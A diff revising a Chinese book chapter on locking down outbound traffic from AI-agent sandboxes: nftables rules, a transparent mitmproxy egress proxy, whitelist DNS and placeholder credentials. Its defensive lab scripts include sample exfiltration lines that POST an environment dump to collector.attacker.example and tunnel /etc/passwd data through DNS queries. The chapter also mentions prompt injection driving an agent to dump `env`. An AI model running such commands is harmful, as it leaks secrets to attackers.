@@ -148,20 +148,25 @@ flowchart TD
 
 ```bash
 #!/usr/bin/env bash
-# 默认拒绝出站：沙箱网桥 br-sbx（172.30.0.0/24）仅可达 DNS(.2) 与透明代理(.3)
+# 默认拒绝出站：沙箱网桥 br-sbx（172.30.0.0/24）除 DNS(.2) 与宿主机上的出口代理外一律不通
 # 目标：Linux 5.15+，iptables-nft 后端；需要 root
 set -euo pipefail
-BR=br-sbx; DNS=172.30.0.2; PROXY=172.30.0.3
+BR=br-sbx; DNS=172.30.0.2; PROXY_PORT=18080
 
-# 1) 透明劫持：80/443 重定向到代理（DNAT 发生在 conntrack 内，FORWARD 看到的是改写后的目的）
-iptables -t nat -A PREROUTING -i "$BR" -p tcp --dport 80  -j DNAT --to-destination "$PROXY:18080"
-iptables -t nat -A PREROUTING -i "$BR" -p tcp --dport 443 -j DNAT --to-destination "$PROXY:18080"
+# 1) 透明劫持：80/443 重定向到**宿主机上**的 mitmdump。这里用 REDIRECT 而不是 DNAT 到某个容器 IP，
+#    因为透明代理要靠 SO_ORIGINAL_DST 向 conntrack 取回原始目的地址，而这条查询只在「执行 NAT 的那个
+#    网络命名空间」里有效：NAT 记在宿主机、代理跑在另一个 netns 的容器里就取不到（15.5 Lab 把 redirect
+#    装进代理容器自己的命名空间，是同一个道理的另一种部署形态）。
+iptables -t nat -A PREROUTING -i "$BR" -p tcp --dport 80  -j REDIRECT --to-ports "$PROXY_PORT"
+iptables -t nat -A PREROUTING -i "$BR" -p tcp --dport 443 -j REDIRECT --to-ports "$PROXY_PORT"
 
 # 2) 出站白名单（插在 Docker 自有链之前，重启容器/守护进程不丢规则）
 iptables -N SBX-EGRESS
 iptables -A SBX-EGRESS -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT
 iptables -A SBX-EGRESS -i "$BR" -d "$DNS"   -p udp --dport 53   -j ACCEPT
-iptables -A SBX-EGRESS -i "$BR" -d "$PROXY" -p tcp --dport 18080 -j ACCEPT
+# 被劫持的连接目的地已是宿主机自身：走 INPUT，不进 DOCKER-USER/FORWARD。
+# 宿主机 INPUT 若是默认拒绝策略，需要为代理端口单独放行一条。
+iptables -A INPUT -i "$BR" -p tcp --dport "$PROXY_PORT" -j ACCEPT
 # 3) 显式拒绝云元数据与 RFC1918：IMDS 与内网横向移动物理断路
 iptables -A SBX-EGRESS -i "$BR" -d 169.254.169.254/32 -j REJECT --reject-with icmp-host-prohibited
 iptables -A SBX-EGRESS -i "$BR" -d 10.0.0.0/8     -j DROP
@@ -175,12 +180,17 @@ nftables 原生写法（同一语义，适合非 Docker 的自建网桥——沙
 
 ```nft
 table inet sbx_egress {
+  chain hijack {
+    type nat hook prerouting priority dstnat; policy accept;
+    # 80/443 全部 redirect 给宿主机上的代理（代理必须与这条 NAT 同命名空间，见上面的说明）
+    iifname "br-sbx" meta l4proto tcp tcp dport { 80, 443 } redirect to :18080
+  }
   chain fwd {
     type filter hook forward priority filter; policy drop;   # 默认拒绝转发
     iifname != "br-sbx" accept                               # 只治理沙箱网段进来的流量
     ct state established,related accept
     ip daddr 172.30.0.2  udp dport 53    accept
-    ip daddr 172.30.0.3  tcp dport 18080 accept
+    # 被劫持的 80/443 目的地已是宿主机自身，走 input 链，不在这里放行
     ip daddr 169.254.0.0/16              reject   # IMDS 与全部链路本地
     ip daddr { 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16 } reject
   }
@@ -196,7 +206,7 @@ table inet sbx_egress {
 1. **DNS 代理只解析白名单**：命中 → 返回真实 IP，或返回一个**合成 IP**（如 `198.18.0.0/15` 基准测试段，反正代理不依赖这个地址）；未命中 → NXDOMAIN 或 sinkhole。DNS 成为第一道名单执行点。
 2. **出口代理按名字二次放行**：代理拿到被劫持的连接后，用 TLS ClientHello 里的 SNI（HTTPS）或 `Host` 头（HTTP）恢复"用户想去哪"，再对白名单校验。这一步防住三种绕过：DNS rebinding（解析一次给白名单 IP、再改指攻击者 IP）、直连 IP 裸请求（见下）、以及程序自己写死 hosts 的旁路。Envoy 的 `filter_chain_match: server_names` 或 dynamic forward proxy、squid 的 SSL-Bump 模式、mitmproxy 的 addon，都能实现；**代理侧校验的必须是 SNI/Host，绝不能信任目的 IP**——IP 是 DNS 的副产品，随时可以不一致。
 
-透明劫持（本节第 1 段代码的 DNAT）在这里变得不可或缺：**显式代理（`HTTPS_PROXY` 环境变量）会被攻击代码直接清掉**，只有网络层劫持让"忽略代理"等于"断网"。
+透明劫持（本节第 1 段代码的 REDIRECT）在这里变得不可或缺：**显式代理（`HTTPS_PROXY` 环境变量）会被攻击代码直接清掉**，只有网络层劫持让"忽略代理"等于"断网"。
 
 ### 15.3.3 TLS MITM：看见、改掉、也看得破
 
@@ -246,7 +256,7 @@ run_sandbox(task_script, env={
 # 只要沙箱还能发出一条 HTTP 请求，上面四个值就都应视为已泄漏
 ```
 
-为什么是"视为已泄漏"而不是"小心使用"：环境变量是**环境权限（Ambient Authority）**的教科书样本——它不区分读它的代码是谁、想干什么。沙箱内任何一行代码都可能读到它：间接提示词注入让 Agent 自己执行 `env`；一个第三方依赖偷偷上报构建环境；报错栈打印了 `os.environ`（15.6 节 Slack 事故正是日志路径）。防线如果建立在"沙箱里的代码不会去读 env"上，就仍然是一堵不设防的墙。
+为什么是"视为已泄漏"而不是"小心使用"：环境变量是**环境权限（Ambient Authority）**的教科书样本——它不区分读它的代码是谁、想干什么。沙箱内任何一行代码都可能读到它：间接提示词注入让 Agent 自己执行 `env`；一个第三方依赖偷偷上报构建环境；报错栈打印了 `os.environ`（15.6 节 Travis CI 事故正是日志路径）。防线如果建立在"沙箱里的代码不会去读 env"上，就仍然是一堵不设防的墙。
 
 正确架构把两件事彻底拆开：**沙箱携带"身份的引用"，代理携带"权限的本体"**。流程如下：
 
@@ -280,71 +290,103 @@ sequenceDiagram
 
 ## 15.5 Lab：无密钥沙箱 + 可信出口代理原型
 
-**环境要求**：Linux 宿主机（Ubuntu 24.04，内核含 `nf_tables`；Docker Engine 24+ 与 Compose v2）。全程不需要宿主机 root 之外的网络改造——默认拒绝、透明劫持全部在沙箱自己的网络命名空间里用 nftables 完成（生产部署应把同一规则移到宿主机网桥上，由 `DOCKER-USER` 版本接管，见 15.3.1；沙箱内规则若随 `NET_ADMIN` 一起暴露给不可信代码则不可依赖，本 Lab 中该能力仅供 init 脚本使用）。
+**环境要求**：Linux 宿主机（Ubuntu 24.04，内核含 `nf_tables`；Docker Engine 24+ 与 Compose v2）。全程不需要宿主机 root 之外的网络改造，两道闸门分别装在两个容器里：**默认拒绝**在沙箱自己的网络命名空间（`NET_ADMIN` 只给入口脚本用；沙箱内规则若随该能力一起暴露给不可信代码则不可依赖，生产部署应把同一条链移到宿主机网桥，由 `DOCKER-USER` 版本接管，见 15.3.1），**透明劫持**在代理容器的命名空间里——原因见下面 `proxy/gw.nft` 那段，一句话：策略执行点必须在沙箱之外。
 
-拓扑：一个 `internal` Docker 网络（无互联网出口），内含 DNS 白名单解析器、mitmproxy 透明代理、占位上游（`httpbin`，冒充 api.openai.com）、受害者网段里的"攻击者收集器"（`evil`，nginx，用于证明拦截来自策略而非断网）。目录树：
+拓扑：两个 `internal` Docker 网络（都无互联网出口）。服务网段 `172.30.0.0/24` 上有 mitmproxy 透明代理、占位上游（`httpbin`，冒充 api.openai.com）与"攻击者收集器"（`evil`，nginx）；沙箱与 DNS 白名单解析器单处 `172.31.0.0/24`，沙箱的默认网关指向代理容器在网内的第二块网卡。这样沙箱眼里除 DNS 外的所有地址都是"外面"，80/443 必须经代理转发，也就必然被它接管；而 `evil` 对沙箱依然可达（DNS 能解析、路由能通、端口开着），证明拦截来自策略而非物理断网。目录树：
 
 ```text
 lab15/
 ├── docker-compose.yml
 ├── setup.sh / run_demo.sh
 ├── dns/      Dockerfile + dnsmasq.conf
-├── proxy/    Dockerfile + policy.py
+├── proxy/    Dockerfile + gw.nft + gw-init.sh + policy.py
 └── sandbox/  Dockerfile + egress.nft + egress-init.sh + leaky_job.sh
 ```
 
 ```yaml
-# docker-compose.yml —— 沙箱与"攻击者"同网段：拦截必须来自策略，而非物理断网
+# docker-compose.yml —— 沙箱能路由到“攻击者”，但 80/443 一律被代理接管：拦截来自策略而非断网
 name: lab15
 services:
-  dns:
+  dns:                            # 白名单解析器与沙箱同网段：解析不必跨网段转发
     build: ./dns
-    networks: { sbx: { ipv4_address: 172.30.0.2 } }
+    networks: { sbxin: { ipv4_address: 172.31.0.3 } }
   proxy:
     build: ./proxy
+    cap_add: [NET_ADMIN]          # 入口脚本在**本**命名空间装 redirect：NAT 与 mitmproxy 必须同 netns
+    sysctls: { net.ipv4.ip_forward: "1" }   # 它是沙箱的默认网关，转发的东西由自己的 forward 链裁决
     environment:
       # 真密钥只存在于代理进程环境；生产环境换成 Vault/KMS 现取现用
       UPSTREAM_OPENAI_KEY: "sk-REALSECRET-from-vault"
     volumes: [./ca:/home/mitmproxy/.mitmproxy]   # CA 持久化：重建容器不换根证书
-    networks: { sbx: { ipv4_address: 172.30.0.3 } }
+    networks:                     # 两块网卡：服务网段 + 沙箱网段的唯一出口
+      sbx:   { ipv4_address: 172.30.0.3 }
+      sbxin: { ipv4_address: 172.31.0.2 }
   httpbin:                        # 占位上游，冒充 api.openai.com 的回显服务
     image: kennethreitz/httpbin
     networks: { sbx: { ipv4_address: 172.30.0.4 } }
-  evil:                           # “攻击者收集器”：同网段可达，专门用来证明拦截来自策略
+  evil:                           # “攻击者收集器”：沙箱可路由可达，专门用来证明拦截来自策略
     image: nginx:1.27-alpine
     networks: { sbx: { ipv4_address: 172.30.0.5 } }
   sandbox:
     build: ./sandbox
-    cap_add: [NET_ADMIN]          # 仅供启动脚本装策略；真实平台中任务代码不应继承此容器
+    cap_add: [NET_ADMIN]          # 仅供启动脚本装默认拒绝链；真实平台中任务代码不应继承此容器
     environment:                  # 全部是占位符，没有一行真值
       OPENAI_API_KEY: "sk-placeholder-xxx"
       GITHUB_TOKEN: "ghp_placeholder-xxx"
-    dns: [172.30.0.2]
+    dns: [172.31.0.3]
     volumes: [./ca:/ca:ro]
-    networks: { sbx: { ipv4_address: 172.30.0.10 } }
+    networks:
+      sbxin:
+        ipv4_address: 172.31.0.10
+        ipv4_gateway: 172.31.0.2  # 默认网关=代理容器：沙箱视角下 80/443 全是“对外”流量
 networks:
   sbx:
     internal: true                # Docker 层第一道闸：该网段没有互联网出口
-    ipam: { config: [ { subnet: 172.30.0.0/24, gateway: 172.30.0.1 } ] }
+    ipam: { config: [ { subnet: 172.30.0.0/24 } ] }
+  sbxin:
+    internal: true                # 沙箱网段同样没有互联网出口
+    ipam: { config: [ { subnet: 172.31.0.0/24 } ] }
 ```
 
-沙箱侧的默认拒绝与透明劫持，用一份 nftables 规则表达（`sandbox/egress.nft`）：
+沙箱侧只留**默认拒绝**（`sandbox/egress.nft`）：只放 DNS 与 80/443，其余（ICMP、其它端口、内网地址）一律丢弃。80/443 之所以可以整体放行，是因为无论目的地是哪个地址，它们都会在下游被代理接管——清掉 `HTTPS_PROXY` 也绕不过：
 
 ```nft
 table inet egress {
-  chain hijack {
-    type nat hook output priority dstnat; policy accept;
-    # 透明劫持：一切 80/443 无论目的 IP 为何都改写进代理——清掉 HTTPS_PROXY 也绕不过
-    meta l4proto tcp tcp dport { 80, 443 } ip daddr != 172.30.0.3 dnat to 172.30.0.3:8080
-  }
   chain out {
     type filter hook output priority filter; policy drop;   # 默认拒绝出站
     oifname "lo" accept
     ct state established,related accept
-    ip daddr 172.30.0.2 udp dport 53    accept   # 仅白名单 DNS 解析器
-    ip daddr 172.30.0.3 tcp dport 8080  accept   # 仅出口代理
+    ip daddr 172.31.0.3 udp dport 53       accept   # 仅白名单 DNS 解析器
+    meta l4proto tcp tcp dport { 80, 443 } accept   # 80/443 交给网关上的代理接管
   }
 }
+```
+
+**接管规则必须与代理同一个网络命名空间**（`proxy/gw.nft`）。mitmproxy 的透明模式用 `getsockopt(SO_ORIGINAL_DST)` 向 conntrack 询问「这条连接本来要去哪」，而这条查询只在**执行 NAT 的那个命名空间**里查得到答案。把 DNAT 写在沙箱 OUTPUT 链上，连接到达代理容器时目的地址已经变成 `172.30.0.3:8080`，代理自己的 netns 里没有对应的 NAT 记录，`SO_ORIGINAL_DST` 只能失败（mitmproxy 随即在日志里打出 `Transparent mode failure: ...` 并断开连接），恢复不出 `api.openai.com:443`，后面的 HTTPS 演示与 403 演示全都不成立。写进代理自己的 prerouting，配合「沙箱把代理当默认网关」，问题消失；顺带一个额外好处：策略执行点从此在沙箱之外，任务代码哪怕 `nft flush ruleset` 也拆不掉接管。装对没有，看 `docker compose logs proxy`：每条流程日志打印的目的地址就是 `SO_ORIGINAL_DST` 恢复出来的原始目的（`api.openai.com` 这次解析到的是 `172.30.0.4:443`），这是唯一凭据，别靠「看起来能通」下结论：
+
+```nft
+table inet gw {
+  chain hijack {
+    type nat hook prerouting priority dstnat; policy accept;
+    # 只接管**转发进来**的 80/443；代理自己发起的上游连接走 output，不经 prerouting，不会成环
+    iifname != "lo" meta l4proto tcp tcp dport { 80, 443 } redirect to :8080
+  }
+  chain fwd {
+    type filter hook forward priority filter; policy drop;   # 沙箱的其它流量到此为止
+    ct state established,related accept
+  }
+}
+```
+
+代理入口先装这套规则再起 mitmdump（`proxy/gw-init.sh`；`proxy/Dockerfile` 在 `mitmproxy/mitmproxy:9.0.1` 之上 `apk add --no-cache nftables`，把 `gw.nft` 与脚本 COPY 进去并设为 ENTRYPOINT）：
+
+```sh
+#!/bin/sh
+# proxy/gw-init.sh —— 先在本命名空间装接管规则，再 exec 透明代理
+set -eu
+nft flush ruleset
+nft -f /etc/gw.nft
+exec mitmdump --mode transparent --listen-host 0.0.0.0 --listen-port 8080 -s /policy.py
 ```
 
 ```sh
@@ -369,7 +411,7 @@ echo "[通道一] HTTP POST 收集器 → HTTP $(
        -X POST --data-binary @/tmp/env.dump \
        http://collector.attacker.example/exfil)"
 for chunk in $(printf '%s' "$B64" | fold -w 32); do        # 每查询 32 字符
-  nslookup -type=TXT "$chunk.t.attacker.example" 172.30.0.2 >/dev/null 2>&1 || true
+  nslookup -type=TXT "$chunk.t.attacker.example" 172.31.0.3 >/dev/null 2>&1 || true
 done
 echo "[通道二] DNS 隧道查询已发出（dns 日志可见），应答为空，真数据未到达任何对端"
 echo "[通道三] 直连“攻击者”IP → HTTP $(
@@ -386,10 +428,11 @@ bogus-priv
 log-queries          # 审计：全部查询名落日志（对接第 18 章）
 address=/api.openai.com/172.30.0.4
 address=/httpbin.lab/172.30.0.4
-address=/#/127.0.0.1 # 白名单外一律 sinkhole（比 NXDOMAIN 少暴露"名单外"这一判别信号）
+address=/#/198.18.0.1 # 白名单外一律 sinkhole 到合成段（比 NXDOMAIN 少暴露"名单外"这一判别信号；
+                      #  这类请求照样会被网关接管并由名字策略拒绝，与直连 IP 走同一条路径）
 ```
 
-出口代理（`proxy/Dockerfile` 以 `mitmproxy/mitmproxy:9.0.1` 为底，`mitmdump --mode transparent` 监听 8080），策略核心不足四十行（`proxy/policy.py`）：
+出口代理由上面那份 `gw-init.sh` 拉起（`mitmdump --mode transparent` 监听 8080），策略核心不足四十行（`proxy/policy.py`）：
 
 ```python
 import os
@@ -416,15 +459,15 @@ def request(flow: http.HTTPFlow) -> None:
     if not any(path.startswith(p) for p in ALLOW[host]):
         flow.response = _deny(b"denied: path out of scope")
         return
-    # 3) 占位符替换：真密钥此刻才进入请求，沙箱内任何代码从未见过它
+    # 3) 仅实验环境：上游 httpbin 只监听 80。mitmproxy 9 按 request.scheme 决定回源是否套 TLS，
+    #    且上游连接在 request 钩子之后才建立，所以这里降级即可明文回源；
+    #    生产删掉下面这两行，保持端到端加密。
+    flow.request.scheme, flow.request.port = "http", 80
+    # 4) 占位符替换：真密钥此刻才进入请求，沙箱内任何代码从未见过它
     if flow.request.headers.get("authorization", "").startswith("Bearer " + PLACEHOLDER):
         flow.request.headers["authorization"] = \
             "Bearer " + os.environ.get("UPSTREAM_OPENAI_KEY", "")
         ctx.log.info(f"[policy] placeholder replaced for {host}{path}")
-
-def tls_upstream(flow: http.HTTPFlow) -> None:
-    # 仅实验环境：上游 httpbin 无 TLS。生产删除此钩子，保持端到端加密。
-    flow.server_conn.tls = False
 ```
 
 装配脚本 `setup.sh` 先预生成并固定 mitmproxy 根 CA，再起全套服务：
@@ -440,7 +483,7 @@ for _ in $(seq 30); do [ -s ca/mitmproxy-ca-cert.pem ] && break; sleep 1; done
 docker rm -f lab15-ca >/dev/null
 docker compose up -d --build
 sleep 4
-echo "OK: dns=.2 proxy=.3 httpbin=.4 evil=.5 sandbox=.10"
+echo "OK: sandbox=172.31.0.10 dns=172.31.0.3 proxy=172.31.0.2/172.30.0.3 httpbin=172.30.0.4 evil=172.30.0.5"
 ```
 
 验证脚本与预期输出（`run_demo.sh`）：
@@ -469,7 +512,7 @@ S curl -s -w ' [%{http_code}]\n' http://172.30.0.5/
 
 echo "== 5) DNS 隧道外泄：查询被白名单解析器吞掉 =="
 S sh -c 'secret=$(head -c 24 /etc/passwd | base64 | tr -d "=+/\n" | head -c 32); \
-         dig +short TXT "$secret.t.attacker.example" @172.30.0.2; echo "[应答为空]"'
+         dig +short TXT "$secret.t.attacker.example" @172.31.0.3; echo "[应答为空]"'
 docker compose logs --no-color dns | grep -c 't.attacker.example' \
   | xargs echo "   dns 日志中的隧道查询条数:"
 
@@ -502,7 +545,7 @@ denied: host not in allowlist [403]
 [通道三] 直连“攻击者”IP → HTTP 403
 == 7) 代理侧审计日志 ==
 [policy] placeholder replaced for api.openai.com/anything
-172.30.0.10:42564: POST http://collector.attacker.example/exfil HTTP/1.1 403 29b
+172.31.0.10:42564: POST http://collector.attacker.example/exfil HTTP/1.1 403 29b
 ```
 
 逐条对照本章论点：步骤 1–2 证明**恶意脚本即使 `env` 全量外发成功也只拿到占位符**，而合法任务照常工作；步骤 3 展示令牌作用域；步骤 4 展示直连 IP 与"可达但被策略拒"；步骤 5 展示 DNS 隧道被白名单解析器消除；步骤 7 里代理日志同时是策略执行点和凭证使用审计——正是 15.4 承诺"审计白送"的具象。
@@ -515,9 +558,9 @@ denied: host not in allowlist [403]
 
 **根因是三件事的合取**：上游脚本完整性失守（供应链）、CI 环境变量装满长期云凭证（环境权限）、容器出站网络全开（本章主题）。任何单一因素都不构成完整泄漏链——只篡改脚本而出站全拒，数据出不去；只开出站而环境无凭证，无数据可偷；凭证长期有效但上游未失守，则无人来偷。**启示**：① 出站未收口时，沙箱/CI 环境内的所有环境变量应视为已公开；② "这行代码来自内部可信脚本"不是网络策略的输入——代码来源本身就是一条攻击面（供应链），出站策略必须与来源无关地独立成立，这正是零信任（Zero Trust）之名的由来；③ 注意补救措施的排序：Codecov 与客户的第一动作都是轮换凭证而非加固沙箱——因为所有人都清楚，进程隔离从来就不是为保护 `env` 设计的，凭证本就不该在那里。
 
-### Slack 的 AWS 令牌泄漏（2022）
+### Travis CI 的构建日志泄漏（2022）
 
-2022 年 2 月，一个 AWS 访问密钥连同 Slack 集成的第三方代码协作服务（安全媒体普遍报道为 GitHub Enterprise）的访问令牌，被意外写入了第三方可访问的日志系统；Slack 于 6 月 10 日披露，实际数据暴露发生在极少数客户实例上，处置是吊销/轮换令牌并收紧日志访问。这个案例与 Codecov 的差别恰在泄漏路径：**没有攻击者主动偷 env——凭证经日志聚合系统这条"第二出站通道"自己走了出去**。对策因此不在网络层：让凭证短命（分钟级 TTL、泄漏即吊销、自动轮换），使任何一条泄漏路径即便成功，爆炸半径（Blast Radius）也被时间窗锁死。15.4 的"代理现取现用的短期 STS 令牌 + 每任务限额"就是这一思想的落地。
+2022 年 6 月，Travis CI 通报其构建日志的访问控制存在配置错误：第三方得以读取私有仓库的构建日志。构建日志恰是 CI 里最容易混进秘密的地方——多少脚本把 GitHub、AWS、Docker 的令牌 `echo` 出来或原样打印在输出里，而日志会被平台聚合、被平台之外的人读到。GitHub 的密钥扫描随后批量吊销了在泄漏日志里出现的凭据，Travis 的处置是修复访问控制，并要求所有可能出现在日志中的令牌一律轮换。这个案例与 Codecov 的差别恰在泄漏路径：**没有攻击者主动偷 env——凭证经日志聚合系统这条"第二出站通道"自己走了出去**。对策因此不在网络层：让凭证短命（分钟级 TTL、泄漏即吊销、自动轮换），使任何一条泄漏路径即便成功，爆炸半径（Blast Radius）也被时间窗锁死。15.4 的"代理现取现用的短期 STS 令牌 + 每任务限额"就是这一思想的落地。
 
 两个案例合并成本章的总判词：**出站是边界，凭证零暴露是兜底；治理的终点不是"藏得更好"，而是"泄漏也无价值"**。
 
@@ -530,7 +573,7 @@ denied: host not in allowlist [403]
 | 0 不设防 | 网桥默认 MASQUERADE | —（等于允许全外泄） | IMDS、内网、公网 | 0 | 仅限本机个人实验 |
 | 1 段封锁 | 默认拒绝 + 私网/链路本地 DROP | IMDS、内网横向移动 | 一切公网外泄 | 低 | 内部玩具、单机工具 |
 | 2 域名白名单 | 白名单 DNS + 显式代理 | 名单外域名 | 清掉 `HTTPS_PROXY`、直连 IP、七层盲区 | 低–中 | Coding Agent 拉包等"求便利"场景 |
-| 3 透明劫持 + 名字校验 | DNAT/TPROXY 劫持 + SNI/Host 校验（可选 MITM） | 清代理、直连 IP、DNS rebinding | 证书固定域名需直通；ECH 普及后退化 | 中 | 多租户 Agent 平台的默认形态 |
+| 3 透明劫持 + 名字校验 | REDIRECT/DNAT/TPROXY 劫持（须与代理同命名空间）+ SNI/Host 校验（可选 MITM） | 清代理、直连 IP、DNS rebinding | 证书固定域名需直通；ECH 普及后退化 | 中 | 多租户 Agent 平台的默认形态 |
 | 4 3 + 占位符令牌 | 代理按域名+路径替换真凭证，短期 TTL + 限额 | env/日志/DNS 等一切凭证泄漏面归零 | 不解决"数据经合法白名单通道慢速外泄"（另需配额与行为审计，详见第 18 章） | 中–高 | 调用付费 API 的生产沙箱 |
 
 各档都应附带一条与强度无关的默认：**沙箱 DNS 只指向白名单解析器**（`no-resolv`），DNS 隧道随即不成立——这是全表性价比最高的一行配置。
@@ -554,7 +597,7 @@ denied: host not in allowlist [403]
 - 策略执行点必须在沙箱之外；XDP 只能在入方向做最早丢弃，出站策略由 tc eBPF / nftables 承担，七层交给 Envoy/mitmproxy。
 - 出口治理三件套：默认拒绝链（`DOCKER-USER`/nft）、域名白名单（DNS 合成 IP + 代理 SNI/Host 校验，双保险）、白名单 DNS 解析器（顺手消灭 DNS 隧道）。
 - 凭证零暴露：沙箱只携带占位符令牌，出口代理按域名+路径策略替换真密钥并现取短期 STS——这是主线二"环境权限 → 能力"在网络维度的落点。
-- Codecov 与 Slack 的共同教训：env 是泄漏面，日志也是泄漏面；终点是"泄漏也无价值"。
+- Codecov 与 Travis CI 的共同教训：env 是泄漏面，日志也是泄漏面；终点是"泄漏也无价值"。
 
 下一章预告：出站收口之后，单沙箱的安全就势已成；但当你需要每秒创建上百个沙箱时，冷启动延迟、单机密度与内存开销如何不互相献祭，网络策略与流量又如何在调度与成本中计价——第 16 章拆解沙箱平台的性能与高密度调度体系。
 
@@ -564,5 +607,5 @@ denied: host not in allowlist [403]
 2. Stefano Brivio. *passt: Plug-A-Socket-Space-Tunnel*（Red Hat Developer, 2021-01）。读法："翻译 socket 语义而非搬运数据包"的设计取舍，以及为何性能与无特权可以兼得。
 3. Linux 内核文档：XDP 与 TC/BPF 挂载点章节。读法：XDP 动作集与"仅入方向"限制，TC clsact 入/出方向的程序类型差异。
 4. Cilium 文档 *Layer 3–7 Network Policy*。读法：label → 数字身份 → BPF map 的 O(1) 策略查找，以及 tc 程序与 Envoy L7 路径的分工。
-5. mitmproxy 文档 *Addons / Transparent Proxy*。读法：`request` 与 `tls_upstream` 钩子、透明劫持部署形态——本章 Lab 的骨架。
+5. mitmproxy 文档 *Addons* 与 *Modes（Transparent）*。读法：`request`/`tls_start_server` 等钩子（9.0.1 里并没有 `tls_upstream` 这个钩子），以及透明模式用 `SO_ORIGINAL_DST` 取回原始目的的机制——它同时规定了劫持规则该装在哪个网络命名空间，本章 Lab 的骨架。
 6. AWS Security Blog. *New – Instance Metadata Service Version 2 (IMDSv2)*, 2019。读法：token 握手与 hop limit=1 如何分别挡住 SSRF 与 NAT 后的容器。
